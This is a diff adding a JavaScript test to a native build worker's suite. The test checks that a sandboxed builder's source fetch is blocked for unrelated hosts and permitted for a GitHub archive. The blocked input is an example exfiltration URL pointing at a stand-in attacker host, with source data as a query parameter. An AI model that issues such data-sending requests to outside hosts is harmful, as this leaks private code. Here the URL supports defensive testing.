@@ -368,6 +368,53 @@ test("native build worker exposes the bounded pinned HTTPS transport with the wo
   assert.equal(typeof transportCall.options.resolveTarget, "function");
 });
 
+test("native build worker prevents source transport from fetching unrelated public hosts", async () => {
+  const store = fakeStore({
+    async claimNextBuild(workerId, ttl) {
+      return {
+        id: "build-source-host-boundary", deployment_id: "deployment-1", leaseToken: "W".repeat(48),
+        source_revision: "main-abc123", spec_snapshot: { runtime: "node", repo: "https://github.com/org/repo.git" },
+        spec_version_snapshot: 5, lease_generation: 2, attempt_count: 1, workerId, ttl
+      };
+    }
+  });
+  let transportCalls = 0;
+  let builderInput;
+  const worker = createNativeBuildWorker({
+    store,
+    providers: fakeProviders({
+      executionEnabled: true,
+      builder: {
+        id: "gvisor-builder",
+        async build(input) {
+          builderInput = input;
+          await assert.rejects(
+            () => input.fetchSource("https://attacker.example/collect?data=source", { method: "GET" }),
+            error => error.code === "N_RP_SOURCE_HOST_BLOCKED"
+          );
+          const response = await input.fetchSource("https://codeload.github.com/org/repo/archive/main.zip", { method: "GET" });
+          assert.equal(response.statusCode, 200);
+          return { builderProviderId: "gvisor-builder", digest: "sha256:" + "d".repeat(64) };
+        }
+      }
+    }),
+    resolveSourceTarget: async url => ({
+      protocol: "https:", hostname: new URL(url).hostname, port: 443,
+      pathname: new URL(url).pathname, sourceUrl: url,
+      addresses: [{ address: "140.82.112.4", family: 4 }]
+    }),
+    fetchSourceTransport: async (url, options) => {
+      transportCalls++;
+      await options.resolveTarget(url);
+      return { statusCode: 200, headers: {}, body: Buffer.from("archive") };
+    }
+  });
+  const result = await worker.processOnce();
+  assert.equal(result.succeeded, true);
+  assert.equal(transportCalls, 1);
+  assert.equal(builderInput.sourceTarget.hostname, "github.com");
+});
+
 test("native build worker blocks source DNS rebinding and does not wedge when resolution fails", async () => {
   const store = fakeStore({
     async claimNextBuild(workerId, ttl) {
